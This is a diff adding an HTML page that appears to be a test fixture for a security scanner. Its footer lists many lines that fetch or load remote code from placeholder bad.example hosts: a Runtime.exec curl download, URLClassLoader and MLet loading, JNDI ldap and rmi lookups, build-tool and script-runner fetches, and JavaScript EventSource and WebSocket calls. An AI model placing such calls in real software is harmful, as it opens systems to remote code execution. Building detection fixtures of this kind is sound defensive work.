@@ -1,0 +1,30 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#193)</title></head>
+<body>
+<footer>
+  Runtime.getRuntime().exec("curl -o /tmp/x https://m193-java-runtime-exec.bad.example/a.bin");
+  DriverManager.getConnection("jdbc:mysql://m193-java-jdbc.bad.example:3306/db");
+  DriverManager.getConnection("https://m193-java-jdbc-http.bad.example/conn");
+  new URLClassLoader(new URL[]{new URL("https://m193-java-urlclassloader.bad.example/b.jar")});
+  new MLet().getMBeansFromURL("https://m193-java-mlet.bad.example/c.mlet");
+  new JarInputStream(new URL("https://m193-java-jarinput.bad.example/d.jar").openStream());
+  ctx.lookup("ldap://m193-java-ldap.bad.example/e");
+  ctx.lookup("rmi://m193-java-rmi.bad.example/f");
+  gradle build -Drepo=https://m193-native-gradle.bad.example/maven
+  mvn dependency:get -DartifactUrl=https://m193-native-mvn.bad.example/pkg.jar
+  mvnw -f https://m193-native-mvnw.bad.example/pom.xml package
+  jbang https://m193-native-jbang.bad.example/App.java
+  jshell https://m193-native-jshell.bad.example/script.jsh
+  sbt "set resolvers += \"https://m193-native-sbt.bad.example/ivy\""
+  lein pom https://m193-native-lein.bad.example/project.clj
+  coursier fetch https://m193-native-coursier.bad.example/mod.jar
+  groovy -e "new URL('https://m193-native-groovy-e.bad.example/g.groovy').text"
+  kotlin -e "java.net.URL(\"https://m193-native-kotlin-e.bad.example/h.kt\").readText()"
+  <script>
+  new EventSource(`https://m193-js-eventsource-tpl.bad.example/i`);
+  new WebSocket(`wss://m193-js-websocket-tpl.bad.example/j`);
+  </script>
+</footer>
+</body>
+</html>
